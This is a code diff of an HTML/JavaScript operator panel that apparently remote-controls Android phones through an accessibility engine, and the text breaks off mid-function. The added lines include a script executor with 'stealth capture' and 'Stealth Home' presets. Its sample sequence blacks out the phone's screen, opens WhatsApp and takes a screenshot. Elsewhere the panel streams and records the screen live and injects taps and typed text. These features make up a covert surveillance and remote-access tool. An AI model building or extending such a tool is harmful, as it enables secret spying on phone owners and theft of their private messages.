+                Controls &amp; Scripts
+            </button>
+            <button class="tab-btn" data-tab="tab-stream" onclick="switchTab('tab-stream')">
+                <svg class="svg-icon" viewBox="0 0 24 24"><rect x="2" y="3" width="20" height="14" rx="2" ry="2"></rect><line x1="8" y1="21" x2="16" y2="21"></line><line x1="12" y1="17" x2="12" y2="21"></line></svg>
+                Live Stream
+            </button>
+            <button class="tab-btn" data-tab="tab-logs" onclick="switchTab('tab-logs')">
+                <svg class="svg-icon" viewBox="0 0 24 24"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"></path><polyline points="14 2 14 8 20 8"></polyline><line x1="16" y1="13" x2="8" y2="13"></line><line x1="16" y1="17" x2="8" y2="17"></line></svg>
+                History &amp; Logs
+            </button>
         </div>
 
         <!-- ================= CONTROLS TAB ================= -->
         <div class="tab-panel active" id="tab-controls">
             <div class="main-grid">
                 <div>
+                    <!-- One-Click System Controls -->
                     <div class="card">
-                        <div class="card-title"><div class="card-title-text">⚡ One-Click System Controls</div></div>
+                        <div class="card-title">
+                            <div class="card-title-text">
+                                <svg class="svg-icon" viewBox="0 0 24 24" style="color: var(--accent-color);"><polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"></polygon></svg>
+                                One-Click System Controls
+                            </div>
+                        </div>
                         <div class="btn-grid" id="quickActionsGrid">
-                            <button class="btn-action" data-action="HOME" onclick="sendDirectAction('HOME', '', this)"><span class="glyph">🏠</span>Home</button>
-                            <button class="btn-action" data-action="BACK" onclick="sendDirectAction('BACK', '', this)"><span class="glyph">◀️</span>Back</button>
-                            <button class="btn-action" data-action="RECENTS" onclick="sendDirectAction('RECENTS', '', this)"><span class="glyph">🔳</span>Recents</button>
-                            <button class="btn-action" data-action="LOCK_SCREEN" onclick="sendDirectAction('LOCK_SCREEN', '', this)"><span class="glyph">🔒</span>Lock</button>
-                            <button class="btn-action" data-action="OPEN_NOTIFICATIONS" onclick="sendDirectAction('OPEN_NOTIFICATIONS', '', this)"><span class="glyph">🔔</span>Notifications</button>
-                            <button class="btn-action" data-action="OPEN_QUICK_SETTINGS" onclick="sendDirectAction('OPEN_QUICK_SETTINGS', '', this)"><span class="glyph">⚙️</span>Quick Settings</button>
-                            <button class="btn-action" data-action="TAKE_SCREENSHOT" onclick="sendDirectAction('TAKE_SCREENSHOT', '', this)"><span class="glyph">📸</span>Screenshot</button>
-                            <button class="btn-action" data-action="TOGGLE_FLASHLIGHT" onclick="sendDirectAction('TOGGLE_FLASHLIGHT', 'toggle', this)"><span class="glyph">🔦</span>Torch</button>
-                            <button class="btn-action" data-action="PLAY_ALERT_SOUND" onclick="sendDirectAction('PLAY_ALERT_SOUND', '', this)"><span class="glyph">📢</span>Find Ring</button>
-                            <button class="btn-action" data-action="VIBRATE" onclick="sendDirectAction('VIBRATE', '500', this)"><span class="glyph">📳</span>Vibrate</button>
-                            <button class="btn-action" data-action="TOGGLE_BLACK_SCREEN" onclick="sendDirectAction('TOGGLE_BLACK_SCREEN', '', this)"><span class="glyph">🕶️</span>Black Screen</button>
-                            <button class="btn-action" data-action="GET_BATTERY_STATUS" onclick="sendDirectAction('GET_BATTERY_STATUS', '', this)"><span class="glyph">🔋</span>Battery</button>
-                            <button class="btn-action" data-action="GET_DEVICE_INFO" onclick="sendDirectAction('GET_DEVICE_INFO', '', this)"><span class="glyph">ℹ️</span>Device Specs</button>
+                            <button class="btn-action" data-action="HOME" onclick="sendDirectAction('HOME', '', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"></path></svg>Home
+                            </button>
+                            <button class="btn-action" data-action="BACK" onclick="sendDirectAction('BACK', '', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><line x1="19" y1="12" x2="5" y2="12"></line><polyline points="12 19 5 12 12 5"></polyline></svg>Back
+                            </button>
+                            <button class="btn-action" data-action="RECENTS" onclick="sendDirectAction('RECENTS', '', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><rect x="3" y="3" width="18" height="18" rx="2" ry="2"></rect></svg>Recents
+                            </button>
+                            <button class="btn-action" data-action="LOCK_SCREEN" onclick="sendDirectAction('LOCK_SCREEN', '', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>Lock
+                            </button>
+                            <button class="btn-action" data-action="OPEN_NOTIFICATIONS" onclick="sendDirectAction('OPEN_NOTIFICATIONS', '', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><path d="M18 8A6 6 0 0 0 6 8c0 7-3 9-3 9h18s-3-2-3-9"></path><path d="M13.73 21a2 2 0 0 1-3.46 0"></path></svg>Notifications
+                            </button>
+                            <button class="btn-action" data-action="OPEN_QUICK_SETTINGS" onclick="sendDirectAction('OPEN_QUICK_SETTINGS', '', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><circle cx="12" cy="12" r="3"></circle><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1 0 2.83 2 2 0 0 1-2.83 0l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-2 2 2 2 0 0 1-2-2v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83 0 2 2 0 0 1 0-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1-2-2 2 2 0 0 1 2-2h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 0-2.83 2 2 0 0 1 2.83 0l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 2-2 2 2 0 0 1 2 2v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 0 2 2 0 0 1 0 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 2 2 2 2 0 0 1-2 2h-.09a1.65 1.65 0 0 0-1.51 1z"></path></svg>Quick Settings
+                            </button>
+                            <button class="btn-action" data-action="TAKE_SCREENSHOT" onclick="sendDirectAction('TAKE_SCREENSHOT', '', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"></path><circle cx="12" cy="13" r="4"></circle></svg>Screenshot
+                            </button>
+                            <button class="btn-action" data-action="TOGGLE_FLASHLIGHT" onclick="sendDirectAction('TOGGLE_FLASHLIGHT', 'toggle', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"></circle><line x1="12" y1="1" x2="12" y2="3"></line><line x1="12" y1="21" x2="12" y2="23"></line><line x1="4.22" y1="4.22" x2="5.64" y2="5.64"></line><line x1="18.36" y1="18.36" x2="19.78" y2="19.78"></line></svg>Torch
+                            </button>
+                            <button class="btn-action" data-action="PLAY_ALERT_SOUND" onclick="sendDirectAction('PLAY_ALERT_SOUND', '', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><polygon points="11 5 6 9 2 9 2 15 6 15 11 19 11 5"></polygon><path d="M19.07 4.93a10 10 0 0 1 0 14.14M15.54 8.46a5 5 0 0 1 0 7.07"></path></svg>Find Ring
+                            </button>
+                            <button class="btn-action" data-action="VIBRATE" onclick="sendDirectAction('VIBRATE', '500', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><rect x="8" y="2" width="8" height="20" rx="2" ry="2"></rect><line x1="2" y1="8" x2="4" y2="8"></line><line x1="20" y1="8" x2="22" y2="8"></line><line x1="2" y1="16" x2="4" y2="16"></line><line x1="20" y1="16" x2="22" y2="16"></line></svg>Vibrate
+                            </button>
+                            <button class="btn-action" data-action="TOGGLE_BLACK_SCREEN" onclick="sendDirectAction('TOGGLE_BLACK_SCREEN', '', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"></path><line x1="1" y1="1" x2="23" y2="23"></line></svg>Black Screen
+                            </button>
+                            <button class="btn-action" data-action="GET_BATTERY_STATUS" onclick="sendDirectAction('GET_BATTERY_STATUS', '', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><rect x="1" y="6" width="18" height="12" rx="2" ry="2"></rect><line x1="23" y1="11" x2="23" y2="13"></line></svg>Battery
+                            </button>
+                            <button class="btn-action" data-action="GET_DEVICE_INFO" onclick="sendDirectAction('GET_DEVICE_INFO', '', this)">
+                                <svg class="svg-icon" viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"></circle><line x1="12" y1="16" x2="12" y2="12"></line><line x1="12" y1="8" x2="12.01" y2="8"></line></svg>Device Specs
+                            </button>
                         </div>
                     </div>
 
+                    <!-- Sequential Macro & Script Executor Card -->
                     <div class="card">
-                        <div class="card-title"><div class="card-title-text">📱 Launch Mobile Applications</div></div>
+                        <div class="card-title">
+                            <div class="card-title-text">
+                                <svg class="svg-icon" viewBox="0 0 24 24" style="color: var(--accent-color);"><polyline points="16 18 22 12 16 6"></polyline><polyline points="8 6 2 12 8 18"></polyline></svg>
+                                Sequential Script &amp; Macro Executor
+                            </div>
+                        </div>
+                        <div class="card-sub">
+                            Execute a batch of remote commands sequentially in one go with custom delay steps.
+                        </div>
+
+                        <div style="display: flex; gap: 8px; flex-wrap: wrap; margin-bottom: 12px;">
+                            <span class="preset-chip" onclick="loadScriptPreset('stealth_capture')">Capture Sequence</span>
+                            <span class="preset-chip" onclick="loadScriptPreset('black_screen_home')">Stealth Home</span>
+                            <span class="preset-chip" onclick="loadScriptPreset('device_diagnostics')">Diagnostics Batch</span>
+                        </div>
+
+                        <div class="form-group">
+                            <textarea id="scriptPayloadInput" rows="4" placeholder="ENABLE_BLACK_SCREEN;&#10;WAIT:1000;&#10;LAUNCH_APP:com.whatsapp;&#10;WAIT:2000;&#10;TAKE_SCREENSHOT" style="font-family: monospace; font-size: 13px; font-weight: 500;"></textarea>
+                        </div>
+                        <button type="button" class="btn-submit" onclick="executeSequentialScript()">
+                            <svg class="svg-icon" viewBox="0 0 24 24" style="stroke: #01131c;"><polygon points="5 3 19 12 5 21 5 3"></polygon></svg>
+                            Run Sequential Script Batch
+                        </button>
+                    </div>
+
+                    <!-- App Launchers -->
+                    <div class="card">
+                        <div class="card-title">
+                            <div class="card-title-text">
+                                <svg class="svg-icon" viewBox="0 0 24 24" style="color: var(--accent-color);"><rect x="3" y="3" width="7" height="7"></rect><rect x="14" y="3" width="7" height="7"></rect><rect x="14" y="14" width="7" height="7"></rect><rect x="3" y="14" width="7" height="7"></rect></svg>
+                                Launch Mobile Applications
+                            </div>
+                        </div>
                         <div class="app-grid">
                             <div class="app-card" onclick="sendDirectAction('OPEN_APP', 'com.whatsapp', this)">
-                                <div class="app-icon">💬</div><div class="app-name">WhatsApp</div>
+                                <div class="app-icon"><svg class="svg-icon" viewBox="0 0 24 24"><path d="M21 11.5a8.38 8.38 0 0 1-.9 3.8 8.5 8.5 0 0 1-7.6 4.7 8.38 8.38 0 0 1-3.8-.9L3 21l1.9-5.7a8.38 8.38 0 0 1-.9-3.8 8.5 8.5 0 0 1 4.7-7.6 8.38 8.38 0 0 1 3.8-.9h.5a8.48 8.48 0 0 1 8 8v.5z"></path></svg></div>
+                                <div class="app-name">WhatsApp</div>
                             </div>
                             <div class="app-card" onclick="sendDirectAction('OPEN_APP', 'com.google.android.youtube', this)">
-                                <div class="app-icon">🎬</div><div class="app-name">YouTube</div>
+                                <div class="app-icon"><svg class="svg-icon" viewBox="0 0 24 24"><polygon points="23 7 16 12 23 17 23 7"></polygon><rect x="1" y="5" width="15" height="14" rx="2" ry="2"></rect></svg></div>
+                                <div class="app-name">YouTube</div>
                             </div>
                             <div class="app-card" onclick="sendDirectAction('OPEN_APP', 'com.android.chrome', this)">
-                                <div class="app-icon">🌐</div><div class="app-name">Chrome</div>
+                                <div class="app-icon"><svg class="svg-icon" viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"></circle><circle cx="12" cy="12" r="4"></circle><line x1="21.17" y1="8" x2="12" y2="8"></line><line x1="3.95" y1="6.06" x2="8.54" y2="14"></line><line x1="10.88" y1="21.94" x2="15.46" y2="14"></line></svg></div>
+                                <div class="app-name">Chrome</div>
                             </div>
                             <div class="app-card" onclick="sendDirectAction('OPEN_APP', 'com.google.android.apps.maps', this)">
-                                <div class="app-icon">🗺️</div><div class="app-name">Google Maps</div>
+                                <div class="app-icon"><svg class="svg-icon" viewBox="0 0 24 24"><polygon points="1 6 1 22 8 18 16 22 23 18 23 2 16 6 8 2 1 6"></polygon><line x1="8" y1="2" x2="8" y2="18"></line><line x1="16" y1="6" x2="16" y2="22"></line></svg></div>
+                                <div class="app-name">Google Maps</div>
                             </div>
                             <div class="app-card" onclick="sendDirectAction('OPEN_APP', 'com.android.settings', this)">
-                                <div class="app-icon">⚙️</div><div class="app-name">Settings</div>
+                                <div class="app-icon"><svg class="svg-icon" viewBox="0 0 24 24"><circle cx="12" cy="12" r="3"></circle><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 0 1 0 2.83 2 2 0 0 1-2.83 0l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-2 2 2 2 0 0 1-2-2v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 0 1-2.83 0 2 2 0 0 1 0-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1-2-2 2 2 0 0 1 2-2h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 0 1 0-2.83 2 2 0 0 1 2.83 0l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 2-2 2 2 0 0 1 2 2v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 0 1 2.83 0 2 2 0 0 1 0 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 2 2 2 2 0 0 1-2 2h-.09a1.65 1.65 0 0 0-1.51 1z"></path></svg></div>
+                                <div class="app-name">Settings</div>
                             </div>
                             <div class="app-card" onclick="sendDirectAction('OPEN_APP', 'camera', this)">
-                                <div class="app-icon">📷</div><div class="app-name">Camera</div>
-                            </div>
-                            <div class="app-card" onclick="sendDirectAction('OPEN_APP', 'contacts', this)">
-                                <div class="app-icon">👥</div><div class="app-name">Contacts</div>
-                            </div>
-                            <div class="app-card" onclick="sendDirectAction('OPEN_APP', 'calculator', this)">
-                                <div class="app-icon">🧮</div><div class="app-name">Calculator</div>
-                            </div>
-                            <div class="app-card" onclick="sendDirectAction('OPEN_APP', 'com.google.android.deskclock', this)">
-                                <div class="app-icon">⏰</div><div class="app-name">Clock</div>
-                            </div>
-                            <div class="app-card" onclick="sendDirectAction('OPEN_APP', 'com.android.vending', this)">
-                                <div class="app-icon">🛍️</div><div class="app-name">Play Store</div>
-                            </div>
-                            <div class="app-card" onclick="sendDirectAction('DIAL_PHONE', '+1234567890', this)">
-                                <div class="app-icon">📞</div><div class="app-name">Phone</div>
-                            </div>
-                            <div class="app-card" onclick="sendDirectAction('OPEN_APP', 'com.google.android.documentsui', this)">
-                                <div class="app-icon">📁</div><div class="app-name">Files</div>
+                                <div class="app-icon"><svg class="svg-icon" viewBox="0 0 24 24"><path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"></path><circle cx="12" cy="13" r="4"></circle></svg></div>
+                                <div class="app-name">Camera</div>
                             </div>
                         </div>
                     </div>
 
+                    <!-- Custom Command Form -->
                     <div class="card">
-                        <div class="card-title"><div class="card-title-text">🚨 Dispatch Custom Command</div></div>
+                        <div class="card-title">
+                            <div class="card-title-text">
+                                <svg class="svg-icon" viewBox="0 0 24 24" style="color: var(--accent-color);"><path d="M18 3a3 3 0 0 0-3 3v12a3 3 0 0 0 3 3 3 3 0 0 0 3-3V6a3 3 0 0 0-3-3zM6 3a3 3 0 0 0-3 3v12a3 3 0 0 0 3 3 3 3 0 0 0 3-3V6a3 3 0 0 0-3-3z"></path></svg>
+                                Dispatch Custom Command
+                            </div>
+                        </div>
                         <form id="commandForm" onsubmit="dispatchCommand(event)">
                             <div class="form-group">
                                 <label for="targetDeviceId">Target Device</label>
@@ -1053,16 +871,19 @@
                             <div class="form-group">
                                 <label for="action">Action Type</label>
                                 <select id="action" onchange="updatePayloadHint()">
-                                    <optgroup label="📺 Live Screen Stream">
+                                    <optgroup label="Batch Scripts &amp; Sequences">
+                                        <option value="EXECUTE_SCRIPT">EXECUTE_SCRIPT (Run Batch Sequential Commands)</option>
+                                    </optgroup>
+                                    <optgroup label="Live Screen Stream">
                                         <option value="START_SCREEN_STREAM">START_SCREEN_STREAM (Start Live Screen Stream)</option>
                                         <option value="STOP_SCREEN_STREAM">STOP_SCREEN_STREAM (Stop Screen Stream)</option>
                                     </optgroup>
-                                    <optgroup label="🌐 App & Web Launchers">
+                                    <optgroup label="App &amp; Web Launchers">
                                         <option value="OPEN_URL">OPEN_URL (Open website in browser)</option>
                                         <option value="OPEN_APP">OPEN_APP (Launch package e.g. com.whatsapp)</option>
                                         <option value="DIAL_PHONE">DIAL_PHONE (Open phone dialer with number)</option>
                                     </optgroup>
-                                    <optgroup label="🧭 System Navigation & Screen">
+                                    <optgroup label="System Navigation &amp; Screen">
                                         <option value="HOME">HOME (Press Home button)</option>
                                         <option value="BACK">BACK (Press Back button)</option>
                                         <option value="RECENTS">RECENTS (Open Recent Apps Overview)</option>
@@ -1071,27 +892,18 @@
                                         <option value="OPEN_QUICK_SETTINGS">OPEN_QUICK_SETTINGS (Open Quick Settings)</option>
                                         <option value="TAKE_SCREENSHOT">TAKE_SCREENSHOT (Capture Screen)</option>
                                     </optgroup>
-                                    <optgroup label="🛠️ Hardware & Audio Controls">
+                                    <optgroup label="Hardware &amp; Audio Controls">
                                         <option value="TOGGLE_FLASHLIGHT">TOGGLE_FLASHLIGHT (On / Off / Toggle)</option>
                                         <option value="VIBRATE">VIBRATE (Trigger vibration in ms)</option>
                                         <option value="PLAY_ALERT_SOUND">PLAY_ALERT_SOUND (Ring Alarm / Find Phone)</option>
                                         <option value="SET_VOLUME">SET_VOLUME (Set Media Volume 0-100%)</option>
                                         <option value="CLIPBOARD_COPY">CLIPBOARD_COPY (Copy text to phone clipboard)</option>
-                                        <option value="READ_CLIPBOARD">READ_CLIPBOARD (Report phone clipboard content)</option>
                                     </optgroup>
-                                    <optgroup label="👈 Touch & Gesture Automation">
+                                    <optgroup label="Touch &amp; Automation">
                                         <option value="CLICK_TEXT">CLICK_TEXT (Click screen element matching text)</option>
                                         <option value="TYPE_TEXT">TYPE_TEXT (Type text into active input field)</option>
                                         <option value="CLICK_XY">CLICK_XY (Tap screen coordinates x,y)</option>
                                         <option value="SWIPE">SWIPE (Swipe gesture startX,startY,endX,endY)</option>
-                                    </optgroup>
-                                    <optgroup label="📊 Diagnostics & Telemetry">
-                                        <option value="GET_BATTERY_STATUS">GET_BATTERY_STATUS (Battery level, charging, temp)</option>
-                                        <option value="GET_DEVICE_INFO">GET_DEVICE_INFO (OS, specs, storage, resolution)</option>
-                                        <option value="STATUS_CHECK">STATUS_CHECK (Check Accessibility & Overlay Permissions)</option>
-                                        <option value="PING">PING (Request Connectivity Reply)</option>
-                                        <option value="NOTIFY">NOTIFY (Display System Notification Popup)</option>
-                                        <option value="CUSTOM">CUSTOM (Send Custom Raw Payload)</option>
                                     </optgroup>
                                 </select>
                             </div>
@@ -1100,24 +912,25 @@
                                 <input type="text" id="payload" placeholder="e.g. https://google.com">
                                 <small style="color: var(--text-sub); display: block; margin-top: 4px;" id="payloadHelp">Parameter value for selected action.</small>
                             </div>
-                            <button type="submit" class="btn-submit" id="dispatchBtn">🚀 Queue Remote Action</button>
+                            <button type="submit" class="btn-submit" id="dispatchBtn">
+                                <svg class="svg-icon" viewBox="0 0 24 24" style="stroke: #01131c;"><line x1="22" y1="2" x2="11" y2="13"></line><polygon points="22 2 15 22 11 13 2 9 22 2"></polygon></svg>
+                                Queue Remote Action
+                            </button>
                         </form>
                     </div>
                 </div>
 
                 <div>
                     <div class="card">
-                        <div class="card-title"><div class="card-title-text">💡 Quick Tips</div></div>
+                        <div class="card-title"><div class="card-title-text">Quick Tips</div></div>
                         <div class="card-sub" style="margin-bottom:0;">
-                            Use <kbd>Ctrl</kbd>+<kbd>K</kbd> to search any action instantly. Switch the <strong>Target</strong> selector to scope every button, stat, and log to one device. All actions are queued and picked up by the device on its next poll.
+                            Use the target selector to scope action dispatch to specific devices. All actions are executed in real time by the accessibility engine.
                         </div>
                     </div>
                     <div class="card">
-                        <div class="card-title"><div class="card-title-text">🕓 Recent Activity</div></div>
+                        <div class="card-title"><div class="card-title-text">Recent Activity</div></div>
                         <div id="miniActivityFeed" style="display:flex; flex-direction:column; gap:10px; font-size:12.5px;">
-                            <div class="skeleton" style="height:14px; width:90%;"></div>
-                            <div class="skeleton" style="height:14px; width:75%;"></div>
-                            <div class="skeleton" style="height:14px; width:82%;"></div>
+                            <div style="height:14px; width:90%; background: var(--bg-elevated); border-radius: 4px;"></div>
                         </div>
                     </div>
                 </div>
@@ -1130,19 +943,22 @@
                 <div>
                     <div class="card">
                         <div class="card-title">
-                            <div class="card-title-text">📱 Virtual Phone Screen</div>
+                            <div class="card-title-text">
+                                <svg class="svg-icon" viewBox="0 0 24 24" style="color: var(--accent-color);"><rect x="5" y="2" width="14" height="20" rx="2" ry="2"></rect><line x1="12" y1="18" x2="12.01" y2="18"></line></svg>
+                                Virtual Phone Screen
+                            </div>
                             <span id="streamStatusBadge" class="status-badge" style="background-color: var(--border-color); color: var(--text-sub);">STANDBY</span>
                         </div>
-                        <p class="card-sub">💡 <strong>Full Interactive Touch:</strong> Tap to click, drag to swipe/scroll, or record the live stream video below!</p>
+                        <p class="card-sub">Full Interactive Touch: Tap to click, drag to swipe, or record the live stream video below.</p>
 
                         <div style="display: flex; gap: 8px; margin-bottom: 12px;">
-                            <input type="text" id="typeTextInput" placeholder="⌨️ Type text to send to phone..." style="flex: 1; padding: 8px; font-size: 13px;" onkeypress="if(event.key==='Enter') sendTypeText();">
+                            <input type="text" id="typeTextInput" placeholder="Type text to send to phone..." style="flex: 1; padding: 8px; font-size: 13px;" onkeypress="if(event.key==='Enter') sendTypeText();">
                             <button type="button" onclick="sendTypeText()" class="icon-btn" style="background-color: var(--accent-color); color: #01131c; border: none;">Type</button>
                         </div>
 
                         <div class="phone-frame">
-                            <div id="recordingBadge" class="recording-badge" style="display: none;">
-                                <span>🔴 REC</span>
+                            <div id="recordingBadge" class="recording-badge" style="display: none; background: rgba(239,68,68,0.2); color: var(--danger); padding: 4px 8px; border-radius: 4px; font-size: 11px; font-weight: 700;">
+                                <span>REC</span>
                                 <span id="recordTimer">00:00</span>
                             </div>
 
@@ -1155,8 +971,8 @@
                                 <img id="screenImage" style="display: none;" alt="Live Device Screen" onload="drawFrameToCanvas()" />
                                 <canvas id="recordCanvas" style="display: none;"></canvas>
                                 <div id="screenPlaceholder" class="screen-placeholder">
-                                    <div style="font-size: 40px; margin-bottom: 10px;">📱</div>
-                                    <strong>Live Phone Screen Off</strong>
+                                    <svg class="svg-icon" viewBox="0 0 24 24" style="width: 48px; height: 48px; margin-bottom: 10px; color: var(--text-sub);"><rect x="5" y="2" width="14" height="20" rx="2" ry="2"></rect><line x1="12" y1="18" x2="12.01" y2="18"></line></svg>
+                                    <div><strong>Live Phone Screen Standby</strong></div>
                                     <p style="font-size: 12px; color: var(--text-sub); margin-top: 6px;">Click <strong>Start Stream</strong> below to mirror the live phone screen.</p>
                                 </div>
                             </div>
@@ -1170,23 +986,18 @@
                         </div>
 
                         <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-top: 14px;">
-                            <button type="button" onclick="sendDirectAction('START_SCREEN_STREAM', '', this)" style="background-color: var(--success); color: #01230e; font-weight: 700; border: none; padding: 11px; border-radius: var(--radius-sm); cursor: pointer;">▶ Start Stream</button>
-                            <button type="button" onclick="sendDirectAction('STOP_SCREEN_STREAM', '', this)" style="background-color: var(--danger); color: #fff; font-weight: 700; border: none; padding: 11px; border-radius: var(--radius-sm); cursor: pointer;">⏹ Stop Stream</button>
-                            <button type="button" id="recordToggleBtn" onclick="toggleScreenRecording()" style="background-color: var(--danger); color: #fff; font-weight: 700; border: none; padding: 11px; border-radius: var(--radius-sm); cursor: pointer; grid-column: span 2;">🔴 Start Screen Recording</button>
-                        </div>
-                        <div class="hint-row">
-                            <span>🖱️ Click = Tap</span>
-                            <span>🖐️ Drag = Swipe</span>
-                            <span>🖲️ Scroll wheel = Page scroll</span>
+                            <button type="button" onclick="sendDirectAction('START_SCREEN_STREAM', '', this)" style="background-color: var(--success); color: #01230e; font-weight: 700; border: none; padding: 11px; border-radius: var(--radius-sm); cursor: pointer;">Start Stream</button>
+                            <button type="button" onclick="sendDirectAction('STOP_SCREEN_STREAM', '', this)" style="background-color: var(--danger); color: #fff; font-weight: 700; border: none; padding: 11px; border-radius: var(--radius-sm); cursor: pointer;">Stop Stream</button>
+                            <button type="button" id="recordToggleBtn" onclick="toggleScreenRecording()" style="background-color: var(--danger); color: #fff; font-weight: 700; border: none; padding: 11px; border-radius: var(--radius-sm); cursor: pointer; grid-column: span 2;">Start Screen Recording</button>
                         </div>
                     </div>
                 </div>
 
                 <div>
                     <div class="card">
-                        <div class="card-title"><div class="card-title-text">📈 Stream Info</div></div>
+                        <div class="card-title"><div class="card-title-text">Stream Info</div></div>
                         <div class="card-sub" style="margin-bottom: 0;">
-                            Stream frames refresh automatically every 300&nbsp;ms while live. Use the recorder to save a local <code>.webm</code> clip of what you're viewing — recording happens entirely in your browser and is not stored on the server.
+                            Stream frames refresh automatically while live. Recording captures live video frames into a WebM video file.
                         </div>
                     </div>
                 </div>
@@ -1196,20 +1007,14 @@
         <!-- ================= LOGS TAB ================= -->
         <div class="tab-panel" id="tab-logs">
             <div class="card">
-                <div class="card-title"><div class="card-title-text">📋 Command Queue &amp; History</div></div>
-                <div class="table-toolbar">
-                    <div class="search-box"><input type="text" id="commandsSearch" placeholder="Search commands…" oninput="fetchCommands()"></div>
-                    <button class="filter-chip active" data-status="ALL" onclick="setCommandFilter('ALL', this)">All</button>
-                    <button class="filter-chip" data-status="PENDING" onclick="setCommandFilter('PENDING', this)">Pending</button>
-                    <button class="filter-chip" data-status="EXECUTED" onclick="setCommandFilter('EXECUTED', this)">Executed</button>
-                </div>
+                <div class="card-title"><div class="card-title-text">Command Queue &amp; History</div></div>
                 <div class="table-container">
                     <table>
                         <thead>
                             <tr><th>Device</th><th>Action</th><th>Status</th><th>Time</th></tr>
                         </thead>
                         <tbody id="commandsTable">
-                            <tr><td colspan="4" class="empty-state"><span class="emoji">📭</span>No commands dispatched yet</td></tr>
+                            <tr><td colspan="4" class="empty-state">No commands dispatched yet</td></tr>
                         </tbody>
                     </table>
                 </div>
@@ -1217,11 +1022,7 @@
 
             <div class="card">
                 <div class="card-title">
-                    <div class="card-title-text">📡 Received Telemetry &amp; Diagnostics Events</div>
-                    <span style="font-size: 12px; color: var(--text-sub);" id="lastUpdatedText">Auto-updating…</span>
-                </div>
-                <div class="table-toolbar">
-                    <div class="search-box"><input type="text" id="eventsSearch" placeholder="Search events…" oninput="fetchEvents()"></div>
+                    <div class="card-title-text">Received Telemetry &amp; Diagnostics Events</div>
                 </div>
                 <div class="table-container" style="max-height: 420px;">
                     <table>
@@ -1229,7 +1030,7 @@
                             <tr><th>Time</th><th>Device ID</th><th>Event Type</th><th>Content / Telemetry Log</th></tr>
                         </thead>
                         <tbody id="eventsTable">
-                            <tr><td colspan="4" class="empty-state"><span class="emoji">🛰️</span>No events received yet</td></tr>
+                            <tr><td colspan="4" class="empty-state">No events received yet</td></tr>
                         </tbody>
                     </table>
                 </div>
@@ -1239,815 +1040,120 @@
 
     <script>
         const API_BASE = "";
-        let lastSeenAlertTimestamp = 0;
         let globalDeviceId = localStorage.getItem('selectedDeviceId') || 'ALL';
-        let commandStatusFilter = 'ALL';
-        let knownCommandIds = new Set();
-        let knownEventKeys = new Set();
-        let isFirstCommandsLoad = true;
-        let isFirstEventsLoad = true;
-        let consecutiveFetchFailures = 0;
 
-        /* ---------------- Theme ---------------- */
-        function applyTheme(theme) {
-            if (theme === 'light') {
-                document.documentElement.setAttribute('data-theme', 'light');
-                document.getElementById('themeGlyph').innerText = '☀️';
-            } else {
-                document.documentElement.removeAttribute('data-theme');
-                document.getElementById('themeGlyph').innerText = '🌙';
+        function loadScriptPreset(type) {
+            const input = document.getElementById('scriptPayloadInput');
+            if (type === 'stealth_capture') {
